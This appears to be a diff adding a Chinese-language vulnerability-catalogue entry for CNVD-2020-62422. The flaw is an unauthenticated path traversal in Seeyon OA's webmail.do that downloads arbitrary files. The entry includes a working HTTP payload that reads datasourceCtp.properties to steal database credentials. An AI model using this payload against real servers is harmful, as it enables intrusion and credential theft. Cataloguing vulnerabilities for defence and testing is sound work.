@@ -1,0 +1,54 @@
+---
+title: 致远OA webmail.do 任意文件下载
+severity: high
+product: seeyon-oa
+versions: V5, V8
+ports: 80, 8080
+keywords: CNVD-2020-62422, file_download, path_traversal, 无需认证, 国产, oa, 致远, Seeyon, webmail.do, seeyon-oa
+entry: 确认目标存在 /seeyon/webmail.do 接口
+verified: false
+sources: WgpSec AboutSecurity · Vuln/web/seeyon-oa/CNVD-2020-62422.md
+---
+
+## 指纹
+
+- 致远
+- Seeyon
+- webmail.do
+
+## 漏洞描述
+
+致远OA webmail.do 接口的 doDownloadAtt 方法存在路径穿越漏洞，可下载服务器任意文件，包括数据库配置等敏感信息。
+
+## 影响版本
+
+- V5
+- V8
+
+## 前置条件
+
+- 无需认证，可直接利用
+- 目标需开放 webmail.do 接口
+
+## 利用步骤
+
+1. 确认目标存在 `/seeyon/webmail.do` 接口
+2. 构造路径穿越参数，通过 `doDownloadAtt` 方法请求任意文件
+3. 读取 `datasourceCtp.properties` 等敏感配置获取数据库凭据
+
+## Payload
+
+```http
+GET /seeyon/webmail.do?method=doDownloadAtt&filename=../../conf/datasourceCtp.properties&filePath=../conf/datasourceCtp.properties HTTP/1.1
+Host: target
+```
+
+可读取数据库配置等敏感文件。
+
+## 验证方法
+
+响应中包含数据库连接配置（如 JDBC URL、用户名、密码）。
+
+## 参考
+
+- 上游条目：WgpSec AboutSecurity `Vuln/web/seeyon-oa/CNVD-2020-62422.md`
